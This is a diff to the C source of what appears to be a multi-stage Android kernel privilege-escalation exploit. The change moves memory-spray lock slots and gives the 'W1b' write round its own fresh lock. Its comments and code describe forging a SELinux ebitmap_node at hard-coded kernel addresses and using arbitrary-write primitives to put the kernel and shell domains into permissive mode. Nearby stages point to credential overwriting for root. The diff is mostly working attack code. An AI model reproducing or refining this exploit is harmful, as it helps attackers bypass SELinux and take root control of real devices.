@@ -1123,16 +1123,18 @@ static const uint32_t s6_slots[S6_NSLOT] = {
 #define X27_BOOTID_DATA 0xFFFFFF800A10D8D0ULL
 
 /* ---- stage 6d: SELinux permissive_map --------------------------------------
- * Free S-page area 0x100..0x5FF (P fields live at 0x60/0x7c/0x9c..0xb0/0x450/
- * 0x668/0x6a0/0x850/0x860/0x8f0..0x920, A=0x600 prio=0x6a0, slots 0x700..0xE10,
- * magic 0xE30..0xE80, RC_MAGIC 0x300).
+ * Free S-page area (avoid: P fields 0x60/0x7c/0x9c..0xb0/0x450/0x668/0x6a0/
+ * 0x850/0x860/0x8f0..0x920, A=0x600 prio=0x6a0, S3_P_OFF 0x200 used as the
+ * stamped parent in probe/oracle rounds (writes 0x208!), probe lock 0x500..0x574,
+ * slots 0x700..0xE14, magic 0xE30..0xE80, RC_MAGIC 0x300).
  * Fake ebitmap_node (0x40 bytes): next@+0, maps[6]@+8, startbit@+0x38.
  * startbit = 679 (X27 kernel type) -> window 679..1062 covers kernel=679
  * (maps[0] bit 0) and shell=1054 (maps[5] bit 55). */
-#define S6D_EBM_OFF     0x100u   /* fake ebitmap_node */
+#define S6D_EBM_OFF     0x100u   /* fake ebitmap_node (0x100..0x13F) */
 #define S6D_SCR_OFF     0x180u   /* W2 right-value side-write landing (8 bytes) */
-#define S6D_W1_SLOT     0x200u   /* fresh lock for W1; W1b reuses it (leaf) */
-#define S6D_W2_SLOT     0x280u   /* fresh lock for W2 */
+#define S6D_W1_SLOT     0x580u   /* fresh lock for W1 (0x580..0x5F4) */
+#define S6D_W1B_SLOT    0x780u   /* fresh lock for W1b (0x780..0x7F4) */
+#define S6D_W2_SLOT     0x870u   /* fresh lock for W2 (0x870..0x8E4) */
 #define S6D_STARTBIT    ((uint64_t)X27_TYPE_KERNEL)
 
 static int g_root_mode = 0;
@@ -1162,8 +1164,9 @@ static void s6_build_payload(uint8_t *pg, uint64_t S) {
     *(uint64_t *)(pg + S6_MAGIC_R + 8) = S6_MAGIC_R2_VAL;
     *(uint64_t *)(pg + S6_MAGIC_Z) = S6_MAGIC_Z_VAL;
     *(uint64_t *)(pg + S6_MAGIC_Z + 8) = S6_MAGIC_Z2_VAL;
-    /* stage 6d: fresh W1/W2 locks + fake ebitmap_node */
+    /* stage 6d: fresh W1/W1b/W2 locks + fake ebitmap_node */
     s3_put_lock(pg, S, S6D_W1_SLOT, 0, 0);
+    s3_put_lock(pg, S, S6D_W1B_SLOT, 0, 0);
     s3_put_lock(pg, S, S6D_W2_SLOT, 0, 0);
     {
         uint8_t *e = pg + S6D_EBM_OFF;
@@ -1574,8 +1577,9 @@ static int s6_cred_stage(uint64_t S, uint64_t task) {
  *   W1  right: pc=pd_node-8, R=ebm  -> *(pd_node)=ebm ; *(ebm)=pd_node-8
  *   W1b leaf : pc=ebm-8           -> *(ebm)=0 (clear dirty node->next)
  *   W2  right: pc=pd_hibit-8, R=scr -> *(pd_hibit)=scr (low32>type) ; *(scr)=pd_hibit-8
- * W1b reuses W1's lock (leaf re-stamp with W already in tree is safe); W2 uses
- * a fresh lock (a right/variant stamp must not reuse a lock holding W). */
+ * All three use separate fresh locks (each 0x80-slot); fresh leaf-zero was
+ * verified in TEST_Z, and avoiding a lock that already holds W removes any
+ * dependency on rb-tree reuse semantics. */
 static int s6d_stage(uint64_t S) {
     uint8_t *buf = malloc(SPRAY_LEN);
     if (!buf) return 1;
@@ -1609,9 +1613,9 @@ static int s6d_stage(uint64_t S) {
            (unsigned long long)w1se, (unsigned long long)(pd_node - 8),
            w1 ? "OK" : "FAIL");
     fflush(stdout);
-    /* W1b */
+    /* W1b (fresh lock too: avoids re-stamping a lock whose tree already holds W) */
     if (w1) {
-        rc = s6_do_round(S, S6D_W1_SLOT, ebm - 8, 0, 0, 0, 0, NULL);
+        rc = s6_do_round(S, S6D_W1B_SLOT, ebm - 8, 0, 0, 0, 0, NULL);
         if (rc) { printf("[s6d] W1b round failed rc=%d\n", rc); fflush(stdout); free(buf); return rc; }
         if (s6_peek_fd(g_s6_sfd, buf) == 0) {
             nxt = *(uint64_t *)(buf + S6D_EBM_OFF);
